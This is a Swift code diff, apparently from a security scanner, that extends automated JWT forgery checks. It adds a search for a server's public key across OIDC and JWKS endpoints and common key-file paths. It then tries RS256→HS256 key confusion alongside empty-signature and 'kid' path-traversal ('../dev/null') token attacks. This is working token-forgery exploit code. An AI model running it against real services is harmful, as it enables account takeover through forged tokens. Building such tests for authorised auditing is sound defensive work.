@@ -165,18 +165,37 @@ extension TestAccounts {
                        "The signature isn't checked at all - anyone can edit their token")
         await tryToken("signature removed", JWTForge.json(header) + "." + JWTForge.json(tampered) + ".",
                        "A token with an empty signature is accepted")
-        // RS256 -> HS256 confusion with the issuer's public key
-        if let iss = payload["iss"] as? String, let jwks = URL(string: iss + "/.well-known/jwks.json") {
-            let res = await a.http.fetch(jwks, timeout: 10)
-            let keys = ((parseJSON(res.text) as? J)?.a("keys")) ?? []
-            let key = keys.first { $0.s("kid") == header.s("kid") } ?? keys.first
-            if let key {
-                var h = header; h["alg"] = "HS256"
-                for (i, k) in JWTForge.pems(n: key.s("n"), e: key.s("e")).enumerated() {
-                    await tryToken("RS256→HS256 key confusion (format \(i + 1))", JWTForge.hs256(h, tampered, key: k),
-                                   "The server verifies HS256 using its RSA public key as the secret - anyone can mint tokens")
-                    if !accepted.isEmpty { break }
+        // RS256 -> HS256 confusion with the server's PUBLIC key, from wherever an attacker would find it
+        var keys: [Data] = []
+        let origin = ReconContext.origin(of: url)
+        var jwksURLs = [origin + "/.well-known/jwks.json", origin + "/jwks.json"]
+        if let iss = payload["iss"] as? String { jwksURLs.insert(iss + "/.well-known/jwks.json", at: 0) }
+        if let oidc = parseJSON((await a.http.fetch(URL(string: origin + "/.well-known/openid-configuration")!, timeout: 8)).text) as? J, let j = oidc.str("jwks_uri") { jwksURLs.insert(j, at: 0) }
+        for ju in jwksURLs where keys.isEmpty {
+            guard let u = URL(string: ju), a.budget() else { continue }
+            let list = ((parseJSON((await a.http.fetch(u, timeout: 8)).text) as? J)?.a("keys")) ?? []
+            if let k = list.first(where: { $0.s("kid") == header.s("kid") }) ?? list.first(where: { $0.s("kty") == "RSA" }) {
+                keys = JWTForge.pems(n: k.s("n"), e: k.s("e"))
+            }
+        }
+        if keys.isEmpty {
+            for p in ["/jwt.pub", "/public.pem", "/publickey.pem", "/public_key.pem", "/jwtRS256.key.pub", "/encryptionkeys/jwt.pub", "/keys/jwt.pub", "/keys/public.pem"] {
+                guard let u = URL(string: origin + p), a.budget() else { continue }
+                let t = (await a.http.fetch(u, timeout: 8)).text
+                if t.contains("-----BEGIN") && t.contains("PUBLIC KEY") {
+                    let trimmed = t.trimmingCharacters(in: .whitespacesAndNewlines)
+                    keys = [Data(t.utf8), Data((trimmed + "\n").utf8), Data(trimmed.utf8)]
+                    a.r.note("Recon: found a public signing key at \(p)")
+                    break
                 }
+            }
+        }
+        if !keys.isEmpty {
+            var h = header; h["alg"] = "HS256"
+            for (i, k) in keys.enumerated() {
+                await tryToken("RS256→HS256 key confusion (key format \(i + 1))", JWTForge.hs256(h, tampered, key: k),
+                               "The server verifies HS256 using its RSA public key as the secret - anyone can mint tokens")
+                if !accepted.isEmpty { break }
             }
         }
         var kh = header; kh["alg"] = "HS256"; kh["kid"] = "../../../../../../../../dev/null"
